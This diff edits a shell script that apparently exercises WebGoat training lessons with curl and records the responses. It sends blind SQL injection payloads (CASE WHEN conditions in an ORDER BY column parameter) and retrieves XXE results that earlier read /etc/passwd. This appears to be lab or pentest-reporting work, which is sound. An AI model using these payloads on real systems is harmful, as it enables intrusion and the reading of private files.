@@ -47,11 +47,11 @@ curl -s -b "$J" -G -w $'\n--- HTTP %{http_code}' "$BASE/SqlInjectionMitigations/
   echo "# column=(case when (1=1) then hostname else ip end):"
   curl -s -b "$J" -G "$BASE/SqlInjectionMitigations/servers" \
     --data-urlencode "column=(case when (1=1) then hostname else ip end)" \
-    | python3 -c "import json,sys;d=json.load(sys.stdin);print(' ',d[0]['hostname'],d[0]['ip'])"
+    | python3 -c "import json,sys;d=json.load(sys.stdin);print(*((' ',d[0]['hostname'],d[0]['ip']) if isinstance(d,list) else (' HTTP',d.get('status'))))"
   echo "# column=(case when (1=2) then hostname else ip end):"
   curl -s -b "$J" -G "$BASE/SqlInjectionMitigations/servers" \
     --data-urlencode "column=(case when (1=2) then hostname else ip end)" \
-    | python3 -c "import json,sys;d=json.load(sys.stdin);print(' ',d[0]['hostname'],d[0]['ip'])"
+    | python3 -c "import json,sys;d=json.load(sys.stdin);print(*((' ',d[0]['hostname'],d[0]['ip']) if isinstance(d,list) else (' HTTP',d.get('status'))))"
 } > "$OUT/sqli_orderby_blind.txt"
 
 XML='<?xml version="1.0" encoding="UTF-8"?>
@@ -66,7 +66,7 @@ curl -s -b "$J" -w $'\n--- HTTP %{http_code}' -X POST "$BASE/xxe/simple" \
   echo "GET /WebGoat/xxe/comments"
   echo "Cookie: JSESSIONID=<сесія автентифікованого користувача $U>"
   echo
-  echo "### Відповідь (збережений коментар містить вміст /etc/passwd)"
+  echo "### Відповідь"
   curl -s -b "$J" -w $'\n--- HTTP %{http_code}' "$BASE/xxe/comments"
 } > "$OUT/xxe_file_readback.txt"
 
